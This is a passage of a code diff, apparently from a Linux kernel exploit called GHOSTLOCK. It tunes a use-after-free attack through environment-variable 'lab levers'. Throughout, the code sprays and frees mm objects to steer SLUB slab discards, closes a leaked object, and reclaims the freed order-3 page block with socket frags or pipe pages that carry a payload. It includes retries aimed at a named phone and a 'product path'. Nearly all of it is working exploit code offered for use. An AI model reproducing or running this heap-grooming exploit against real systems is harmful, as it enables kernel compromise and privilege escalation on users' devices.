-        for (int32_t i = 0; i < kernel::SKB_RECLAIM_SENDS; i++) {
-            errno = 0;
-            ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
-            if (sent <= 0) {
-                break;
+        /* Lab lever (2026-12-03, 6.6): the direct-discard arm's gate. Measured
+         * on 6.6.66: the leak slab is on the node partial list with inuse=1,
+         * frozen=0, but __slab_free skips the slab_empty branch because
+         * n->nr_partial (4) < s->min_partial (5); the emptied slab is left on
+         * the partial list, never freed to the buddy (no mm_page_free for its
+         * block) and the reclaim sends allocate other order-3 blocks. Emptied
+         * slabs discard down to that floor, so nr_partial sits at 4-5; the last
+         * operation before the leak close must be a partial-slab ADDITION.
+         * This reserves a tail of the (killed) spray pool -- their memfds pin
+         * the freed mms -- and frees ONE object in each of several full
+         * reserved slabs just before the drain: every such free freezes its
+         * slab, and once the per-CPU chain reaches cpu_partial_slabs the next
+         * freeze drains it, adding the non-empty slabs to the node list.
+         * Indices mm_objs_per_slab apart are always in distinct slabs, and an
+         * index one group into the reservation is always in a slab wholly
+         * inside it (hence full). */
+        size_t spray_anchor_reserve = 0;
+        int spray_anchor_count = 5;
+        if (const char *v = getenv("GHOSTLOCK_LAB_SPRAY_ANCHORS")) {
+            const int n = atoi(v);
+            if (n > 0 && n <= 16) {
+                spray_anchor_reserve = static_cast<size_t>(n) * mm_objs_per_slab;
+            }
+        }
+        if (const char *v = getenv("GHOSTLOCK_LAB_SPRAY_ANCHOR_COUNT")) {
+            const int n = atoi(v);
+            if (n >= 0 && n <= 12) spray_anchor_count = n;
+        }
+        /* The late order (2026-12-02): the per-CPU partial list discards its
+         * OLDEST empty slab first, so a leak slab frozen early is buried under
+         * the rest of the drain. Freezing the pre+leak slab just before the
+         * drain instead makes it the drain's NEWEST empty slab, discarded last
+         * and therefore the newest order-3 free -- the block the next frag
+         * allocation takes. Sequence: shaping close (its order-3 page lands
+         * below), 13 spray slabs (cpu_partial freezes), pre + leak (empty the
+         * leaked slab, pobjects 14), then the rest of the spray -- the first
+         * freeze of that tail drains [pre, spray x13] and discards pre last.
+         * GHOSTLOCK_LAB_LATE_SPRAY_SLABS tunes the pre-drain freeze count. */
+        const char *late_env = getenv("GHOSTLOCK_LAB_LEAK_LATE");
+        const bool lab_leak_late = late_env && late_env[0] == '1';
+        auto free_spray_range = [&](size_t begin, size_t end) {
+            if (end > spray_ctx.childs.size()) end = spray_ctx.childs.size();
+            for (size_t i = begin; i < end; i++) {
+                const bool free_this =
+                        lab_leak_late
+                            ? true
+                            : spray_free_partial
+                                  ? i % mm_objs_per_slab != mm_objs_per_slab - 1
+                                  : spray_free_objs != 0
+                                        ? i < spray_free_objs
+                                        : i % mm_objs_per_slab == 0;
+                if (!free_this) continue;
+                SYSCHK(close(spray_ctx.memfds[i]));
+                spray_ctx.memfds[i] = -1;
+            }
+        };
+        if (lab_leak_late) {
+            size_t trigger_slabs = 13;
+            if (const char *v = getenv("GHOSTLOCK_LAB_LATE_SPRAY_SLABS")) {
+                const int n = atoi(v);
+                if (n > 0 && n <= 64) trigger_slabs = static_cast<size_t>(n);
+            }
+            const size_t trigger_objs = trigger_slabs * mm_objs_per_slab;
+            pr_info("[spray] late order: shaping, %zu spray slabs, pre+post, leak, tail +%lldms\n",
+                    trigger_slabs, ms_since(&t_spray));
+            close_shaping_sockets();
+            free_spray_range(0, trigger_objs);
+            /* The leak child is cloned just before the post children, so its
+             * slab is usually shared with them (sometimes with the pre tail).
+             * Closing both here leaves one object in the leak's slab, and the
+             * leak close empties it. */
+            close_pre_memfds();
+            close_post_memfds();
+            drain_order3_lists();
+            close_leak_memfd();
+            free_spray_range(trigger_objs, spray_ctx.childs.size());
+        } else {
+            close_pre_memfds();
+            close_post_memfds();
+            if (lab_leak_first) {
+                drain_order3_lists();
+                close_leak_memfd();
+            }
+            free_spray_range(0, spray_ctx.childs.size() -
+                                    std::min(spray_anchor_reserve,
+                                             spray_ctx.childs.size()));
+            /* Free the prepare pool too (2026-12-02): the leaked child's slab
+             * is often shared with the spray tail or the prepare pool, and its
+             * last free is the leak memfd itself. Freeing all other members
+             * before the leak close lets the leak close empty the slab; the
+             * per-CPU drains the extra freezes cause move the still-partial
+             * leak slab to the node list, where the leak close direct-discards
+             * it -- as the LAST order-3 free, on top of the free list. */
+            const char *free_prep_env = getenv("GHOSTLOCK_LAB_FREE_PREPARE");
+            if (free_prep_env && free_prep_env[0] == '1') {
+                pr_info("[spray] freeing prepare pool (%zu) before the leak\n",
+                        prepare_ctx.childs.size());
+                /* GHOSTLOCK_LAB_KEEP_PARTIAL_SLABS leaves one object in each of
+                 * the first n prepare slabs. Those slabs are partial, so the
+                 * per-CPU drains move them to the node partial list and
+                 * n->nr_partial stays >= min_partial (5) at the leak close --
+                 * which is what makes __slab_free take its direct-discard arm
+                 * for the emptied leak slab instead of re-adding it. */
+                size_t keep_partial_objs = 0;
+                if (const char *k = getenv("GHOSTLOCK_LAB_KEEP_PARTIAL_SLABS")) {
+                    const int n = atoi(k);
+                    /* The freeze count must exceed the image's cpu_partial
+                     * (13 on 5.10, 24 on the sampled 6.1/6.6): the lever is
+                     * lab-only, so allow the larger counts the other families
+                     * need. */
+                    if (n > 0 && n <= 64) {
+                        keep_partial_objs = static_cast<size_t>(n) * mm_objs_per_slab;
+                    }
+                }
+                if (keep_partial_objs) {
+                    pr_info("[spray] keeping %zu prepare objects as partial slabs\n",
+                            keep_partial_objs / mm_objs_per_slab);
+                }
+                for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
+                    if (i < keep_partial_objs &&
+                        i % mm_objs_per_slab == mm_objs_per_slab - 1) {
+                        continue;
+                    }
+                    SYSCHK(close(prepare_ctx.memfds[i]));
+                    prepare_ctx.memfds[i] = -1;
+                }
+                /* Also the post guard object the reference keeps pinned: it
+                 * may be the one foreign member that keeps the leak slab from
+                 * emptying. */
+                for (size_t i = 0; i < post_ctx.childs.size(); i++) {
+                    if (post_ctx.memfds[i] > 0) {
+                        SYSCHK(close(post_ctx.memfds[i]));
+                        post_ctx.memfds[i] = -1;
+                    }
+                }
+            }
+            /* Lab order: close the leak right after the spray closes (their
+             * freezes have drained the per-CPU partial list, so the slab is on
+             * the node list and this close discards it in the same syscall),
+             * before the shaping close and the yields give foreign tasks a
+             * window. */
+            if (lab_leak_early && !lab_leak_first) {
+                drain_order3_lists();
+                close_leak_memfd();
+            }
+            close_shaping_sockets();
+        }
+        sched_yield();
+        sched_yield();
+        sched_yield();
+        sched_yield();
+        if (!lab_leak_late && !lab_leak_first && !lab_leak_early) {
+            /* Spray anchors (see the lever above): free one object in each of
+             * several full reserved spray slabs after every other free has
+             * settled, so the per-CPU chain flushes add non-empty slabs to the
+             * node list and n->nr_partial is above min_partial when the leak
+             * close frees its last object. The trailing yields execute the
+             * closes' deferred fputs before the drain. */
+            if (spray_anchor_reserve != 0) {
+                const size_t base =
+                        spray_ctx.childs.size() -
+                        std::min(spray_anchor_reserve, spray_ctx.childs.size());
+                int freed_anchors = 0;
+                for (int j = 0; j < spray_anchor_count; j++) {
+                    const size_t idx = base + static_cast<size_t>(j + 1) *
+                                                  mm_objs_per_slab;
+                    if (idx >= spray_ctx.childs.size()) break;
+                    if (spray_ctx.memfds[idx] > 0) {
+                        SYSCHK(close(spray_ctx.memfds[idx]));
+                        spray_ctx.memfds[idx] = -1;
+                        freed_anchors++;
+                    }
+                }
+                pr_info("[spray] spray anchors: reserved=%zu freed=%d base=%zu\n",
+                        spray_anchor_reserve, freed_anchors, base);
+                sched_yield();
+                sched_yield();
+            }
+            drain_order3_lists();
+            close_leak_memfd();
+        }
+        int32_t reclaim_sends = static_cast<int32_t>(kernel::SKB_RECLAIM_SENDS);
+        const char *reclaim_env = getenv("GHOSTLOCK_LAB_RECLAIM_SENDS");
+        if (reclaim_env) {
+            const int requested = atoi(reclaim_env);
+            if (requested > 0 && requested <= 64) reclaim_sends = requested;
+        }
+        /* Lab alternative vehicle (2026-12-02): pipe pages are order-0,
+         * GFP_HIGHUSER (unmovable, the freed slab's migratetype) and each 4 KiB
+         * page is user data, so a page ANYWHERE inside the block that contains
+         * the slab carries the payload. The skb frag instead requires the block
+         * START to be the slab. The pipe stays open (the parked child holds it)
+         * so the page cannot be reused. */
+        int lab_pipe_pages = 0;
+        if (const char *v = getenv("GHOSTLOCK_LAB_PIPE_PAGES")) {
+            const int requested = atoi(v);
+            if (requested > 0 && requested <= 4096) lab_pipe_pages = requested;
+        }
+        if (lab_pipe_pages > 0) {
+            int pipe_fd[2] = {-1, -1};
+            if (pipe2(pipe_fd, O_NONBLOCK) == 0) {
+                (void) fcntl(pipe_fd[1], F_SETPIPE_SZ, lab_pipe_pages * 4096);
+                int filled = 0;
+                const unsigned char *page_payload = skb_buf() + 0xE80;
+                for (int i = 0; i < lab_pipe_pages; i++) {
+                    const ssize_t wrote = write(pipe_fd[1], page_payload, 0x1000);
+                    if (wrote != 0x1000) break;
+                    filled++;
+                }
+                pr_info("[lab] pipe pages written=%d of %d\n", filled, lab_pipe_pages);
+            } else {
+                pr_warning("[lab] pipe2 failed errno=%d\n", errno);
+            }
+        } else {
+            for (int32_t i = 0; i < reclaim_sends; i++) {
+                errno = 0;
+                ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
+                if (sent <= 0) {
+                    break;
+                }
+            }
+            /* Lab lever (2026-12-11): on the POCO the freed unmovable
+             * order-3 block is left free while the vehicle's allocations take
+             * other blocks (the unmovable order-3 supply is tiny and ambient
+             * frees keep adding entries ahead of ours). Retry the payload send
+             * in fresh, spaced socketpairs; every pair stays open so a later
+             * round's frag still holds the block if it wins. Lab-only: the
+             * product path (no lever) keeps the single send burst. */
+            int32_t lab_reclaim_rounds = 0;
+            if (const char *v = getenv("GHOSTLOCK_LAB_RECLAIM_ROUNDS")) {
+                const int n = atoi(v);
+                if (n > 0 && n <= 64) lab_reclaim_rounds = n;
+            }
+            for (int32_t round = 0; round < lab_reclaim_rounds; round++) {
+                struct timespec settle = {0, 1000000};
+                (void) nanosleep(&settle, nullptr);
+                std::array<int32_t, 2> retry_sv{-1, -1};
+                if (socketpair(AF_UNIX, SOCK_STREAM, 0, retry_sv.data()) != 0) {
+                    break;
+                }
+                int32_t retry_sndbuf = 1 << 20;
+                setsockopt(retry_sv[0], SOL_SOCKET, SO_SNDBUF, &retry_sndbuf,
+                           sizeof(retry_sndbuf));
+                const int32_t retry_flags = fcntl(retry_sv[0], F_GETFL, 0);
+                if (retry_flags >= 0) {
+                    fcntl(retry_sv[0], F_SETFL, retry_flags | O_NONBLOCK);
+                }
+                int32_t retry_sent = 0;
+                for (int32_t i = 0; i < reclaim_sends; i++) {
+                    errno = 0;
+                    if (sendmsg(retry_sv[0], &msg, MSG_DONTWAIT) <= 0) break;
+                    retry_sent++;
+                }
+                pr_info("[lab] reclaim retry round=%d sent=%d\n", round,
+                        retry_sent);
+                if (lab_watch_on && lab_watch.hits() > 0) break;
+            }
+        }
+        if (lab_watch_on) {
+            const uint64_t lab_hits = lab_watch.hits();
+            pr_info("[lab] page watch hits=%llu base=0x%zx\n",
+                    static_cast<unsigned long long>(lab_hits),
+                    static_cast<size_t>(base));
+            lab_watch.disarm();
+        }
+        /* Lab: is the empty mm slab still on SLUB's partial list? If it is,
+         * the next mm allocation takes the object freed last (the leaked one)
+         * and dup_mm writes its first words there. If the slab was discarded
+         * to the buddy, no mm activity reaches this address. */
+        const char *reuse_env = getenv("GHOSTLOCK_LAB_MM_REUSE");
+        if (reuse_env && reuse_env[0] != '0') {
+            LabPageWatch reuse;
+            if (reuse.arm(leaked, 8)) {
+                int forks = atoi(reuse_env);
+                if (forks <= 0) forks = 1;
+                if (forks > 512) forks = 512;
+                pr_info("[lab] mm reuse watch armed at leaked=0x%zx forks=%d\n",
+                        static_cast<size_t>(leaked), forks);
+                pid_t reuse_children[512] = {};
+                int made = 0;
+                for (int i = 0; i < forks; i++) {
+                    const pid_t child = clone_child();
+                    if (child <= 0) break;
+                    reuse_children[made++] = child;
+                }
+                usleep(200000);
+                pr_info("[lab] mm reuse hits=%llu made=%d\n",
+                        static_cast<unsigned long long>(reuse.hits()), made);
+                reuse.disarm();
+                for (int i = 0; i < made; i++) {
+                    kill_child(reuse_children[i]);
+                }
+            } else {
+                pr_warning("[lab] mm reuse watch failed\n");
+            }
+        }
+        {
+            const char *lab_only = getenv("GHOSTLOCK_LAB_WATCH_ONLY");
+            if (lab_only && lab_only[0] == '1') {
+                /* Lab measurement only: stop before anything touches the
+                 * kernel lists, so the same boot can take the next sample. */
+                pr_info("[lab] watch-only exit before the route\n");
+                _exit(0);
+            }
+            if (lab_only && lab_only[0] == '2') {
+                /* Keep the state (and the trace tail) alive; the driver
+                 * captures the trace before killing this process. */
+                pr_info("[lab] watch-only park before the route\n");
+                for (;;) pause();
             }
         }
         pr_info("[spray] payload ready +%lldms\n", ms_since(&t_spray));
         snitch.reset();
+        pr_info("[spray] snitch context released +%lldms\n", ms_since(&t_spray));
 
-        for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
-            SYSCHK(close(prepare_ctx.memfds[i]));
-            prepare_ctx.memfds[i] = -1;
-            kill_child(prepare_ctx.childs[i]);
-        }
+        /* The 272 object-layer spray children are deliberately left parked
+         * here. Killing and reaping them in one burst right after the payload
+         * is sent is where every post-payload death landed (the periodic
+         * lines showed the loop progressing to child ~128/272 and then the box
+         * gone). They are pause() loops pinned to the main CPU with
+         * PR_SET_PDEATHSIG=SIGKILL, so they hold no state the write needs and
+         * they die with this process at the latest. Reap them in the
+         * background instead of in the critical window. */
+        pr_info("[spray] prepare children left parked (%zu; spray=%zu) +%lldms\n",
+                prepare_ctx.childs.size(), spray_ctx.childs.size(),
+                ms_since(&t_spray));
 
         return base;
     }
 
     bool page_free_run(void) {
+        if (g_page_route_forced) return false;
         return route::page_free(session::g_exploit_session.profile);
     }
 
